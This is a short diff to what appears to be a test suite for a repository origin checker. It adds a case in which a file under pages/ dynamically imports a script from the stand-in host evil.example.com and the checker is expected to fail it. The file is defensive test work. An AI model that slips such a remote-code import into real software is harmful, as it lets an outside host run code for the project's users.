@@ -183,6 +183,10 @@ new_repo
 write web/arcade_plugin.js 'import("https://evil.example.com/plugin.js");'
 expect fail "code in web/ loading from an unknown host" origins evil.example.com
 
+new_repo
+write pages/game/client/play.js 'import("https://evil.example.com/plugin.js");'
+expect fail "code in pages/ loading from an unknown host" origins evil.example.com
+
 # --- lockfiles ----------------------------------------------------------------
 new_repo
 write Cargo.lock '# lock'
